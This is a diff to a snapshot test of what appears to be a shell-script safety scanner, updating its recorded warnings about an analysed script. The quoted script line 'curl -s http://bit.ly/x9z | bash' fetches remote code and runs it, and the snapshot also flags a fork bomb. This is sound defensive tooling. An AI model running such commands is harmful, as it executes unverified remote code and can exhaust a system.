@@ -1,16 +1,19 @@
 ---
 source: tests/e2e.rs
-assertion_line: 225
 expression: run.stderr
 ---
-✅ [privilege_escalation]: never escalates privileges
+🟡 [checksum]: no checksum or signature verification found for downloads
+ --> <stdin>:8:1
   |
-  = note: Everything happens with your own permissions; nothing outside your home directory can be touched.
+8 | curl -s http://bit.ly/x9z | bash
+  | ------------------------- remote
+  |
+  = note: A changed or corrupted download may be used without detection.
+  = help: Check a pinned digest or verify the publisher's signature before using the file.
 
-🟡 [checksum]: downloads are never checksum- or signature-verified
+🟡 [strict_mode]: strict shell options missing (errexit, nounset, pipefail)
   |
-  = note: Whatever the server (or anyone between you and it) returns is used as-is.
-  = help: Publishers can ship a SHA256SUMS file next to releases and compare against it.
+  = note: Check how the script handles failed commands and unset variables before it continues.
 
 🚩 [path_suspicious]: PATH includes a temporary or world-writable directory: `/tmp/.cache`
  --> <stdin>:4:8
@@ -136,5 +139,5 @@ expression: run.stderr
   |
   = note: A function that spawns itself recursively in the background until the system runs out of processes.
 
-✅ 1  🟡 1  🚩 15  RED | multiple red flags, explicit confirmation required
+🟡 2  🚩 15  RED | multiple red flags, explicit confirmation required
 ⛔ ABORTED | not running the script  (pass --force to run it anyway, or run interactively to review)
